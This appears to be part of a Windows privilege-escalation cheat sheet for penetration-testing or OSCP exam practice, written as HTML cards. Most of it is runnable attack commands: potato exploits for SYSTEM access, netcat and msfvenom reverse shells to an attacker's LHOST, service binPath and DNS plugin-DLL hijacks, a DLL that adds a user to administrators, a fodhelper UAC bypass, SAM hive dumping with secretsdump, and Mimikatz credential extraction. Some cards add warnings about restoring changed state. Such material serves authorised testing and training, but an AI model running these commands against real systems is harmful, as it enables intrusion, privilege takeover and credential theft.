+wmic qfe get Caption,Description,HotFixID,InstalledOn
+Get-HotFix | Sort-Object InstalledOn</code></pre>
+<div class="recheck-strip"><strong>Manual-pass reset:</strong> a recovered credential, admin-capable token, impersonation privilege, writable service/task dependency, saved session, or localhost-only application changes the context. Prove the smallest capability and restart enumeration from the new identity.</div></div>
+</details>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-second-pass">Second-pass enumeration</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Penelope menu: uploads winPEASany.exe and PrivescCheck.ps1 into the cwd
+run upload_privesc_scripts winpeas privesccheck
+
+# Fallback — Kali: pre-stage before the exam
+sudo apt install peass
+mkdir -p $TOOLS
+git clone --depth 1 https://github.com/itm4n/PrivescCheck $TOOLS/PrivescCheck
+
+# WinPEAS staging locations
+ls /usr/share/peass/winpeas/
+
+# Choose the target architecture; WinPEAS generates leads to verify manually
+.\winPEASx64.exe
+
+# Independent basic-only pass with PrivescCheck
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"</code></pre>
+<p class="note">Already staged on this Kali: <code>$TOOLS/privesccheck.ps1</code>; winPEAS as <code>$TOOLS/winpeas-x64.exe</code>, <code>winpeas-x86.exe</code>, <code>winpeas-any.exe</code>, <code>winpeas.bat</code> and <code>winpeas.ps1</code> (no .NET needed for the .bat).</p>
+<div class="callout warn"><strong>Keep the pass bounded:</strong> run manual checks first. Do not add PrivescCheck's <code>-Risky</code>, <code>-Experimental</code>, <code>-Audit</code>, or <code>-Force</code> switches by default. Validate permissions, service/task context, architecture, patch state and a reliable trigger before acting on either tool's output.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-seatbelt">Targeted Seatbelt survey</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># System context and execution controls
+.\Seatbelt.exe OSInfo TokenPrivileges UAC AppLocker WindowsDefender PowerShell
+
+# Privileged consumers and controllable paths
+.\Seatbelt.exe Services AutoRuns ScheduledTasks EnvironmentPath WindowsAutoLogon
+
+# Run credential-adjacent checks deliberately, not as hidden side effects
+.\Seatbelt.exe PowerShellHistory WindowsCredentialFiles WindowsVault
+
+# Save a focused pass when terminal output is unreliable
+.\Seatbelt.exe Services ScheduledTasks EnvironmentPath -outputfile="C:\Windows\Temp\seatbelt.txt"</code></pre>
+<div class="callout warn"><strong>Avoid output blindness:</strong> do not make <code>-group=all -full</code> the default. Run a named bundle that answers the current question, inspect it, then select another bundle. User-focused checks cover only the current user when non-elevated and may cover all users when elevated.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-token-privileges">Token privileges <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<p class="note"><strong>Read the token before choosing an implementation.</strong> A privilege name is a lead, not a guaranteed SYSTEM path. Check the current identity/token, enabled privileges, OS/build/architecture and the selected implementation’s required COM/RPC/service state and trigger. GodPotato, PrintSpoofer, JuicyPotato and RoguePotato have different prerequisites; do not run them as a sequential checklist. Use a marker identity command first and verify the resulting token. If it fails, preserve the named stage/error and return to <a href="privesc.html#windows-privilege-escalation-manual-fallback">manual Windows enumeration</a>.</p><p class="command-context">Target Windows · cmd.exe or PowerShell · read-only token baseline</p><pre data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>whoami /all
+whoami /priv</code></pre><p class="note">SeBackupPrivilege, SeRestorePrivilege, SeTakeOwnershipPrivilege and SeManageVolumePrivilege are separate mechanisms. File writes, owner changes and volume-wide ACL changes below require their own rights, consumer/trigger and captured restoration plan. Removing an exploit binary does not undo those changes. <a href="https://github.com/BeichenDream/GodPotato">GodPotato implementation</a> · <a href="https://github.com/itm4n/PrintSpoofer">PrintSpoofer implementation</a> (checked 2026-10-03).</p>
+<div class="callout" id="potato-selection"><strong>Pick the potato before you run it.</strong> Every one below needs <code>SeImpersonatePrivilege</code> or <code>SeAssignPrimaryTokenPrivilege</code> in your token (<code>whoami /priv</code>) — that shared precondition is not the choice. The choice is the Windows build, the service/RPC state and whether you can run a redirector. They are not a sequential checklist: read the row, run the one that matches, verify the resulting token. Read the target build with <code>systeminfo</code> (the <em>OS Version</em> line) or <code>ver</code> to place it against the rows below.</div>
+<div class="table-wrap"><table><caption>Choose a SeImpersonate / SeAssignPrimaryToken SYSTEM path</caption><thead><tr><th scope="col">Tool</th><th scope="col">Use it when</th><th scope="col">Needs</th><th scope="col">Watch out for</th></tr></thead><tbody>
+<tr><td><code>GodPotato</code></td><td>Modern default — Server 2012–2022, Windows 8–11. Reach for this first when unsure.</td><td>A matching .NET build present (<code>NET2</code>/<code>NET35</code>/<code>NET4</code>).</td><td>Pick the <code>.exe</code> matching the installed runtime; the public binary is AV-flagged.</td></tr>
+<tr><td><code>PrintSpoofer</code></td><td>Windows 10 / Server 2016 / 2019 with the Print Spooler up. No redirector needed.</td><td>Print Spooler (<code>spoolsv.exe</code>) running — <code>sc query spooler</code>.</td><td>Fails silently if the spooler is stopped/disabled → EfsPotato.</td></tr>
+<tr><td><code>EfsPotato</code> / <code>SharpEfsPotato</code></td><td>Spooler disabled, or you want to compile on target to dodge AV.</td><td>MS-EFSR reachable (pipes <code>lsarpc</code>/<code>efsrpc</code>/<code>samr</code>/<code>lsass</code>/<code>netlogon</code>); on-target .NET compiler for the <code>.cs</code>.</td><td>If one pipe is filtered, switch to another before giving up.</td></tr>
+<tr><td><code>RoguePotato</code></td><td>Windows 10 1809+ / Server 2019 where JuicyPotato is dead and you can run a redirector.</td><td>Outbound to a redirector on your Kali:135 (<code>socat tcp-listen:135,reuseaddr,fork tcp:VICTIM:9999</code>).</td><td>Redirector direction is the classic trap: <code>-r</code> = your Kali, <code>-l 9999</code> = local resolver on the victim.</td></tr>
+<tr><td><code>JuicyPotato</code></td><td>Older targets only — Windows 7/8/10 pre-1809, Server 2008/2012/2016.</td><td>A working CLSID from the per-OS list for that build.</td><td>Broken on 1809+/2019+ (COM reflection patched) → RoguePotato / GodPotato / JuicyPotatoNG.</td></tr>
+<tr><td><code>JuicyPotatoNG</code></td><td>Server 2019+ / Windows 11 when you want a JuicyPotato-style local exploit without an external redirector.</td><td>A usable CLSID (one is built in); drives the RPCSS trick on a local port.</td><td>Reliability varies by build — GodPotato is the safer modern default.</td></tr>
+<tr><td><code>SweetPotato</code></td><td>You want one binary to try several triggers without carrying four tools.</td><td>Whichever trigger you select with <code>-e</code> (<code>DCOM</code>/<code>WinRM</code>/<code>EfsRpc</code>/<code>PrintSpoofer</code>) and its prerequisite.</td><td>A convenience wrapper over the primitives above, not a new one.</td></tr>
+</tbody></table></div>
+<p class="note"><strong>Also exist, rarely needed on the exam:</strong> <code>RottenPotato</code>/<code>LonelyPotato</code> (2016 originals, now superseded), <code>DCOMPotato</code> (SYSTEM services reached via specific DCOM objects), <code>MultiPotato</code> (trigger aggregator) and <code>LocalPotato</code> (CVE-2023-21746, patched). Build and download sources for the front-line tools are under <a href="#windows-privilege-escalation-tool-sources">Where to get the Windows privesc tools</a>.</p>
+<p class="command-context">Target Windows · cmd.exe · JuicyPotatoNG — the one front-line tool not in the block below</p>
+<pre><button class="copy" type="button">copy</button><code>.\JuicyPotatoNG.exe -t * -p C:\Windows\System32\cmd.exe -a "/c whoami"</code></pre>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled">
+
+<code># SeImpersonate -&gt; potato. Delivery from the Penelope menu (names are case-sensitive):
+#   run upload_potato GodPotato     -&gt; GodPotato-NET4.exe
+#   run upload_potato PrintSpoofer  -&gt; PrintSpoofer64.exe / PrintSpoofer32.exe
+.\GodPotato-NET4.exe -cmd "cmd /c whoami"   # use the uploaded file name
+.\PrintSpoofer64.exe -i -c powershell.exe
+
+# Older targets (Server 2016 / Win10 pre-1809) where those fail:
+# JuicyPotato needs a working CLSID; RoguePotato needs a redirector on your host
+.\JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c &lt;cmd&gt;" -t * -c {CLSID}
+.\RoguePotato.exe -r LHOST -e "&lt;cmd&gt;" -l 9999
+
+# LOCAL SERVICE / NETWORK SERVICE shell but SeImpersonate is missing from whoami /priv?
+# The task-scheduler trick in FullPowers restores the account's default privileges in a new process
+.\FullPowers.exe -c "C:\Windows\Temp\nc.exe $LHOST $LPORT -e cmd.exe" -z
+# then whoami /priv in the new shell and run the potato from there
+
+# GodPotato blocked or crashing? Same primitive, different trigger:
+.\EfsPotato.exe "cmd /c whoami"            # build on target: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe EfsPotato.cs -nowarn:1691,618
+.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"   # -e: DCOM | WinRM | EfsRpc | PrintSpoofer
+
+# SeBackup may permit backup-mode hive reads in the right context; SeRestore is a distinct write/restore right
+reg save hklm\sam C:\Windows\Temp\sam
+reg save hklm\system C:\Windows\Temp\system
+impacket-secretsdump -sam sam -system system LOCAL
+
+# Observe SeManageVolumePrivilege with whoami /priv before invoking any exploit.
+# CsEnox implementation changes security descriptors across the C: VOLUME:
+# it replaces the Administrators SID with the Users SID, not just a System32 ACL.
+# Use only with an isolated-lab checkpoint and a verified full revert plan.
+# Repairing one directory ACL does not restore this volume-wide operation.
+.\SeManageVolumeExploit.exe
+# Review implementation and impact: https://github.com/CsEnox/SeManageVolumeExploit
+# SeTakeOwnership -&gt; own a privileged file, then replace it (utilman.exe, a service binary)
+takeown /f C:\Windows\System32\Utilman.exe &amp; icacls C:\Windows\System32\Utilman.exe /grant %USERNAME%:F</code>
+</pre>
+<p class="command-context">Target Windows · cmd.exe · confirm the spooler before choosing PrintSpoofer</p>
+<p class="note"><strong>Which GodPotato build?</strong> Match the target's installed .NET: <code>reg query "HKLM\SOFTWARE\Microsoft\NET Framework Setup\NDP" /s</code> (read the <code>Version</code> values) or <code>dir %WINDIR%\Microsoft.NET\Framework</code> — use NET2 for v2/3.5, NET4 for v4.x.</p>
+<pre><button class="copy" type="button">copy</button><code># PrintSpoofer only triggers when the Print Spooler (spoolsv.exe) is RUNNING.
+# Confirm it first; if stopped/disabled, PrintSpoofer fails -&gt; use GodPotato / EfsPotato (no spooler).
+sc query spooler                  # STATE : 4  RUNNING -&gt; PrintSpoofer viable
+tasklist | findstr /i spoolsv     # PowerShell: Get-Service Spooler ; Get-Process spoolsv</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-privileged-groups">Privileged group membership <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<p class="note"><strong>Measure the token and the operation.</strong> Record the current process/thread identity, integrity, enabled privileges and endpoint rights. WinRM, RDP and a group name do not by themselves establish an elevated token or permission to change a service. Use <a href="#selected-service-state">named-service rights and exact restoration</a> before a service change.</p>
+<details class="recipe-variants" id="group-token-reference" data-topic-aliases="" data-content-status="historical" data-current-route="privesc.html#selected-service-state" data-correction="WinRM does not universally supply an elevated token. Measure effective token, groups and the requested operation."><summary>Earlier group/token shortcut · qualify it with measured rights</summary><div class="variant-body"><p class="note">The retained WinRM statement below is not a universal elevation rule. The token and requested operation must be checked separately.</p><p class="note"><strong>Groups are privileges too.</strong> <code>whoami /groups</code> (or <code>net user %USERNAME% /domain</code>) can show a built-in group that is one step from SYSTEM or Domain Admin even when <code>whoami /priv</code> looks empty. Over WinRM the token is already elevated; over RDP/an interactive logon a group may need a high-integrity shell (UAC) before its privileges appear. Every route below changes a service, account or log state: record the original value and restore it.</p></div></details>
+
+<p class="command-context">Target Windows · cmd.exe or PowerShell · read the groups first</p>
+<pre data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>whoami /groups
+net localgroup "Backup Operators" &amp; net localgroup "Server Operators" &amp; net localgroup "Print Operators"</code></pre>
+<p class="note" id="deny-only-batch-logon"><strong>Deny-only group, non-admin, over RDP/interactive?</strong> A privileged group shown as <em>&quot;Group used for deny only&quot;</em> in <code>whoami /groups</code> is a UAC-filtered token, and <code>whoami /priv</code> will be missing its privileges (they are absent, not just disabled). If you are not in Administrators you cannot elevate through UAC: fodhelper and the other bypasses only raise an existing admin's linked token, so a non-admin is met with a credential prompt, not a consent prompt. A <strong>batch logon is not filtered</strong> — run your privileged actions as yourself through a scheduled task created with your own password, and the group becomes enabled (High integrity) with its privileges present. Concept: <a href="windows-token-effective-access.html#session-comparison">identical credentials, different token</a>; then use the Backup Operators reg-save route below.</p>
+<p class="command-context">Target Windows · cmd.exe · needs your own account's cleartext password; delete the task afterwards</p>
+<pre data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>REM 1) create C:\Windows\Temp\bo.bat with the privileged actions, e.g. (Backup Operators):
+REM      reg save hklm\sam C:\Windows\Temp\sam.hive /y
+REM      reg save hklm\system C:\Windows\Temp\system.hive /y
+REM      whoami /priv &gt; C:\Windows\Temp\o.txt 2&gt;&amp;1
+REM 2) run bo.bat as yourself — a batch logon token is NOT UAC-filtered:
+schtasks /create /tn bo /tr "C:\Windows\Temp\bo.bat" /sc once /st 00:00 /ru %USERNAME% /rp "PASSWORD" /f
+schtasks /run /tn bo
+REM    o.txt now shows the group Enabled + SeBackupPrivilege present; the hives are saved
+schtasks /delete /tn bo /f</code></pre>
+<p class="command-context">Target Windows · cmd.exe · lines marked Kali run on Kali</p>
+
+<details class="recipe-variants" id="group-route-examples" data-topic-aliases="" data-content-status="historical" data-current-route="privesc.html#selected-service-state" data-correction="The stock VSS path is not a restoration baseline. Restore only the exact captured configuration and state; validate group rights separately."><summary>Group route examples · capture state and restore recorded values</summary><div class="variant-body"><p class="note">The VSS path shown in this retained illustration is a stock example, not a restoration baseline. Use the exact captured path/arguments and prior account/state. Do not reconstruct an unknown original value from this example.</p><pre><button class="copy" type="button">copy</button><code># Backup Operators -&gt; SeBackup/SeRestore: copy SAM/SYSTEM (or NTDS.dit on a DC, see SeBackup / diskshadow)
+reg save hklm\sam C:\Windows\Temp\sam &amp; reg save hklm\system C:\Windows\Temp\system
+#   Kali, remote, straight to your SMB share:
+sudo impacket-smbserver -smb2support share . -username t -password t &amp;    # modern Windows blocks guest SMB2 — authenticate the receiving share
+impacket-reg "$DOM/$U:$P@$DC" backup -o '\\LHOST\share'
+impacket-secretsdump -sam SAM.save -system SYSTEM.save -security SECURITY.save LOCAL
+
+# Server Operators (DCs) -&gt; reconfigure a service that runs as SYSTEM, start it, then restore
+sc.exe qc VSS                                   # record the original BINARY_PATH_NAME first
+sc.exe config VSS binPath= "C:\Windows\Temp\nc.exe -e cmd.exe LHOST LPORT"
+sc.exe stop VSS &amp; sc.exe start VSS
+sc.exe config VSS binPath= "C:\Windows\system32\vssvc.exe"   # restore the recorded value
+
+# DnsAdmins -&gt; DNS service loads your DLL as SYSTEM on restart (only if you may restart DNS)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o dns.dll   # Kali
+dnscmd DC01 /config /serverlevelplugindll \\LHOST\share\dns.dll
+sc.exe \\DC01 stop dns &amp; sc.exe \\DC01 start dns
+reg delete \\DC01\HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters /v ServerLevelPluginDll /f   # restore
+
+# Account Operators -&gt; create/modify NON-protected users and groups (not Domain Admins/Administrators)
+net user hax P@ssw0rd123! /add /domain          # cmd keeps quotes literally: no quotes
+net group "&lt;non-protected group with useful rights&gt;" hax /add /domain   # pick it from BloodHound
+
+# Print Operators -&gt; SeLoadDriverPrivilege (load a vulnerable driver; old builds only; see recognition card)
+# Event Log Readers -&gt; command lines in the Security log (4688) often carry passwords
+wevtutil qe Security /rd:true /f:text /q:"*[System[(EventID=4688)]]" | findstr /i "/user pass"</code></pre></div></details>
+
+<p class="note">Read-only first: Backup Operators and Event Log Readers expose material without changing the host. Server Operators, DnsAdmins and Account Operators change a service, plugin or account, so log the original value in the <a href="ad.html#nav-state-change-ledger">state-change ledger</a> and undo it after proof. Driver loading for Print Operators is rarely worth it on patched builds.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-tool-sources">Where to get the Windows privesc tools and how to build them</summary><div class="operator-card-body">
+<p class="note">The potatoes and FullPowers ship prebuilt <code>.exe</code> in their GitHub releases: download on Kali, transfer, run. EfsPotato is a single <code>.cs</code> you compile on the target with the bundled .NET compiler, which keeps a flagged binary off disk until you need it. To build any of the C# tools yourself, compile on Windows with <code>csc</code>/Visual Studio or on Kali with Mono (<code>mcs</code>); the resulting <code>.exe</code> is portable.</p>
+<pre data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>REM SeImpersonate / SeAssignPrimaryToken -&gt; SYSTEM (pick one; prerequisites differ)
+REM github.com/BeichenDream/GodPotato   release has GodPotato-NET2/NET35/NET4.exe -&gt; match installed .NET
+.\GodPotato-NET4.exe -cmd "cmd /c whoami"
+REM github.com/itm4n/PrintSpoofer       release PrintSpoofer64.exe
+REM interactive; or -c "C:\Temp\nc.exe LHOST LPORT -e cmd"
+.\PrintSpoofer64.exe -i -c powershell.exe
+REM github.com/CCob/SweetPotato         one exe, choose the trigger
+REM -e DCOM|WinRM|EfsRpc|PrintSpoofer
+.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"
+REM github.com/zcgonvh/EfsPotato        one .cs -&gt; compile ON TARGET, no transfer of a flagged exe
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe EfsPotato.cs -nowarn:1691,618
+REM pipe: lsarpc|efsrpc|samr|lsass|netlogon
+.\EfsPotato.exe "whoami" lsarpc
+REM github.com/ohpe/juicy-potato        older builds; needs a working CLSID from the repo's CLSID list
+.\JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c whoami" -t * -c {CLSID}
+REM github.com/antonioCoco/RoguePotato  -l 9999 runs the rogue OXID resolver ON THE VICTIM, so the
+REM Kali redirector forwards the OXID request back to the VICTIM:9999 (NOT to itself):
+REM   (Kali) socat tcp-listen:135,reuseaddr,fork tcp:VICTIM:9999
+REM -r = Kali (the 135 redirector); -l 9999 = local resolver on this host
+.\RoguePotato.exe -r ATTACKER -e "C:\Windows\System32\cmd.exe" -l 9999
+
+REM Service shell missing SeImpersonate -&gt; restore the account's default privileges first
+REM github.com/itm4n/FullPowers         run AS LOCAL/NETWORK SERVICE
+.\FullPowers.exe -c "C:\Temp\nc.exe LHOST LPORT -e cmd.exe" -z
+
+REM Arbitrary write via SeManageVolume -&gt; volume ACL, then DLL overwrite
+REM github.com/CsEnox/SeManageVolumeExploit
+.\SeManageVolumeExploit.exe
+REM then drop a payload DLL at C:\Windows\System32\spool\drivers\x64\3\Printconfig.dll and trigger PrintNotify</code></pre>
+<p class="note">Kali already carries some of these under <code>/usr/share/windows-resources/</code> (binaries, mimikatz, powersploit) and the full PEASS-ng set in the <code>peass</code> package. Match the build target to the host: GodPotato per .NET version, 32- vs 64-bit for the rest. Every tool here changes process or token state — see the restore notes in the <a href="#windows-privilege-escalation-token-privileges">token</a> and <a href="#windows-privilege-escalation-privileged-groups">group</a> cards. Full offline toolkit catalog and build environments: <a href="tool-sources.html">Tool sources &amp; build</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-service-and-installer-abuse" data-topic-aliases="unquoted service path writable service binary weak service permissions service DACL sc.exe config AlwaysInstallElevated SeManageVolume installer abuse">Service and installer abuse <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<details class="recipe-variants" id="selected-service-state" data-topic-aliases="SCM enumeration denied service query config start stop BINARY_PATH_NAME VSS restore baseline"><summary>One service → effective rights → captured definition → exact restoration</summary><div class="variant-body"><p class="note">Manager enumeration, service query/configuration and start/stop are different permissions. An inventory denial does not settle one evidenced service's rights.</p><p class="command-context">Windows · CMD · one observed service; read before any change</p><pre id="service-read-baseline" data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>set /p &quot;SERVICE=Exact observed service name: &quot;
+sc.exe qc &quot;%SERVICE%&quot;
+sc.exe sdshow &quot;%SERVICE%&quot;
+sc.exe query &quot;%SERVICE%&quot;</code></pre><ol class="workflow-steps"><li>Save the full original definition, including executable path with quoting, arguments, account, dependencies/start settings and running state. Verify effective rights for each operation and the required privileged consumer.</li><li>Change only the justified field. Keep the recorded baseline separate from the working command and capture the exact delta.</li><li>Verify the actual actor/effect. A service start timeout can coexist with a transient effect; it does not establish duration or privilege.</li><li>Restore the recorded field value and prior state, then independently query them again. If only binPath changed, restore that exact string rather than a stock executable path; do not rewrite unrelated settings or assume an unavailable account password.</li></ol><p class="note">If the required operation is denied, return to <a href="output.html#collection-failure-router">the failing stage</a>. Do not promote SCM inventory failure into a global permission conclusion.</p></div></details>
+
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled">
+
+<code># Separate the primitive: writable binary, writable service config, or unquoted path
+sc.exe qc &lt;service&gt;
+sc.exe sdshow &lt;service&gt;
+icacls "C:\Program Files\Vendor\service.exe"
+powershell -c "(Get-Acl 'C:\Program Files\Vendor').Access"
+
+# Change binPath only with proven SERVICE_CHANGE_CONFIG and a restart/trigger path
+sc.exe config &lt;service&gt; binPath= "C:\Windows\Temp\s.exe"
+sc.exe stop &lt;service&gt;
+sc.exe query &lt;service&gt;
+# Wait for STOPPED, then start only when permitted:
+sc.exe start &lt;service&gt;
+
+# Unquoted example: inspect candidate prefixes in execution order, then ACLs
+# C:\Program.exe, C:\Program Files\Vendor.exe, ...
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+# both values must be 1 before relying on an elevated per-user MSI
+msiexec /quiet /qn /i rev.msi</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-dll-hijacking" data-topic-aliases="wlbsctrl.dll TSMSISrv.dll TSVIPSrv.dll ualapi.dll WptsExtensions.dll Printconfig.dll dbgcore.dll phantom DLL missing DLL DLL side-loading DLL search order DLL proxying IKEEXT SessionEnv Spooler">DLL hijacking <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Required chain: privileged process -&gt; controllable DLL name/search path -&gt;
+# writable directory -&gt; matching architecture -&gt; reliable trigger.
+Get-CimInstance Win32_Service | select Name,StartName,PathName,State
+icacls "C:\Path\Checked\By\The\Process"
+
+# In a practice lab, use Process Monitor with filters:
+# Process Name is target.exe; Result is NAME NOT FOUND; Path ends with .dll
+# Confirm the actual search order. Do not infer a hijack from a writable folder alone.</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-dll-hijack-plant">Build and plant the hijack DLL <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Kali: build a DLL matching the process architecture (x64 shown); use exec or a reverse-shell payload
+msfvenom -p windows/x64/exec CMD="net localgroup administrators youruser /add" -f dll -o hijack.dll
+# Target: copy it to the writable directory the process searches first, named exactly what it looks for
+copy hijack.dll "C:\Path\Checked\By\The\Process\&lt;missing&gt;.dll"
+# Trigger: restart the service or re-run the process, then verify the new context (whoami /groups)</code></pre>
+<p>Only after enumeration has confirmed the controllable DLL name, a writable search-path directory and the matching architecture. Revert the planted file and any service state after proving execution.</p></div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-scheduled-tasks">Scheduled tasks <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>schtasks /query /fo LIST /v
+Get-ScheduledTask | ForEach-Object {
+  $_ | Get-ScheduledTaskInfo
+  $_.Actions
+}
+
+# For every privileged task, inspect the action and all dependencies:
+icacls "C:\Path\task-script.ps1"
+powershell -c "(Get-Acl 'C:\Path').Access"
+
+# A privileged schedule is not enough: prove a writable script/binary/config/path
+# and a trigger you can safely observe or invoke.</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-stored-secrets">Stored secrets</summary><div class="operator-card-body">
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled">
+
+<code># Kali package name; some installs expose the upstream script as dpapi.py
+impacket-dpapi masterkey -file &lt;masterkey&gt; -sid &lt;S-1-5-...&gt; -password '&lt;pw&gt;'
+impacket-dpapi credential -file &lt;blob&gt; -key 0x&lt;decrypted&gt;
+# Firefox logins: exfil key4.db + logins.json, decrypt with firepwd</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-runas">Run as another user (RunasCs)</summary><p><a href="runascs-reference.html">Expanded RunasCs usage, logon types, native/remote alternatives and troubleshooting</a></p><div class="operator-card-body">
+<div class="callout"><strong>Use when</strong> you recover a username and password but have no RDP/WinRM/SSH to that identity and your current shell is non-interactive. <code>runas /savecred</code> only reuses an already-stored credential; RunasCs takes the password explicitly.</div>
+<pre><button class="copy" type="button">copy</button><code># Cleartext creds -&gt; command in that user's context (no interactive logon needed)
+.\RunasCs.exe USER PASSWORD "cmd /c whoami"
+.\RunasCs.exe USER PASSWORD powershell.exe -r "${LHOST}:$LPORT"   # reverse shell as that user
+# PowerShell port: Invoke-RunasCs -Username USER -Password PASSWORD -Command ...
+
+# Built-in reuse only when a matching stored credential already exists:
+cmdkey /list
+runas /savecred /user:HOST\admin "cmd /c whoami"</code></pre>
+<p class="note">Confirm the account's logon right (batch/service/interactive) and integrity level; a valid password is not always a usable logon type. A recovered credential is a re-enumeration trigger—revalidate services from the new identity.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-uac-bypass-fodhelper">UAC bypass (fodhelper) <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Capture whether the key and each value already exist; export any existing key first.
+# Do not overwrite it until the backup has been verified.
+# Version/UAC-policy dependent; requires a medium-integrity administrator token
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /d "cmd /c C:\rev.exe" /f
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /f
+C:\Windows\System32\fodhelper.exe
+# Only for a disposable fixture where this entire key was ABSENT beforehand:
+reg delete "HKCU\Software\Classes\ms-settings" /f
+# Otherwise restore only the values/subkeys changed from a verified original backup.</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-exploit-suggester">WES-NG patch triage</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Prepare before the exam while Internet access is available
+mkdir -p $TOOLS
+git clone --depth 1 https://github.com/bitsadmin/wesng $TOOLS/wesng
+uv run $TOOLS/wesng/wes.py --update
+
+# Target: collect built-in system information, then transfer it to Kali
+systeminfo &gt; systeminfo.txt
+
+# Kali: identify candidates offline
+uv run $TOOLS/wesng/wes.py systeminfo.txt
+
+# WES-NG documents false positives caused by incomplete update data.
+# Confirm OS/build/architecture, the exact missing KB, prerequisites and impact
+# before selecting or adapting any exploit.</code>
+</pre>
+<p class="note">Already staged on this Kali with offline definitions: <code>wes.py --definitions $TOOLS/wesng/definitions.zip systeminfo.txt</code> (wes.py otherwise looks for <code>definitions.zip</code> in the current folder).</p>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-mimikatz">Mimikatz</summary><p class="note"><strong>Choose before acquiring:</strong> use the <a href="credential-workflows.html#source-choice">source workflow</a> and <a href="credential-workflows.html#live-session-context">caller/session checks</a>. An appropriate on-host process can use an on-host method even when the original remote user lacks administrative authentication.</p><div class="operator-card-body">
+<details class="recipe-variants"><summary>Retained remote-first convention · apply the source and caller checks above</summary><div class="variant-body"><p class="note">Use a named source and caller/session context before choosing any method. After recovery, refresh only the affected observed capabilities and check <a href="credential-workflows.html#objective-recheck">what the remaining objective needs</a>. The retained remote-first/tool catalogue below is conditional reference.</p><p class="note"><strong>Order:</strong> with an admin credential or hash, start with the <a href="nxc-modules.html#dump-ladder">NetExec dump ladder</a> from Kali. Use Mimikatz when you have a SYSTEM-capable shell and nothing reusable yet. To deliver it, run <code>run upload_credump_scripts mimikatz</code> from the Penelope menu; it uploads <code>mimikatz\x64\mimikatz.exe</code>.</p></div></details>
+<p class="note">Inside the Mimikatz console, replace every <code>$U</code>, <code>$DOMAIN</code>, <code>$NTHASH</code> and path token with its literal value. Mimikatz does not expand Bash or PowerShell variables.</p>
+<div class="callout good"><strong>OSCP status:</strong> OffSec currently names Mimikatz as usable. The feature rule still applies: use explicit credential, token, ticket, and replication operations against assigned targets; do not treat the binary name as blanket permission for unrelated restricted behavior.</div>
+<h3 id="nav-1-establish-context-and-log-locally">1 · Establish context and log locally</h3>
+<pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Before launch: confirm identity, integrity, architecture and relevant privileges
+whoami /user &amp; whoami /groups &amp; whoami /priv
+echo %PROCESSOR_ARCHITECTURE%
+
+# Interactive Mimikatz session
+.\mimikatz.exe
+version
+log mimikatz.log
+token::whoami
+privilege::debug
+
+# One-shot alternative: explicit commands, then exit
+.\mimikatz.exe "privilege::debug" "sekurlsa::ekeys" "exit"</code></pre>
